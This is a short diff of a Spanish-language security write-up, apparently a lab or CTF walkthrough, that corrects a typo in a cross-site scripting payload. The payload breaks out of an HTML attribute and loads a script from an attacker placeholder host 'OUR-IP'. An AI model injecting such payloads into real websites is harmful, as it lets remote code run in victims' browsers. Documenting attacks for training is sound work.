@@ -384,7 +384,7 @@ Creamos el archivo con ese contenido, y ahora, en nuestro payload, en el apartad
 **Payload:**
 
 ```html
-"><script src=http://OUR-IP/script.jd></script>
+"><script src=http://OUR-IP/script.js></script>
 ```
 
 ![[script_remote.png]]
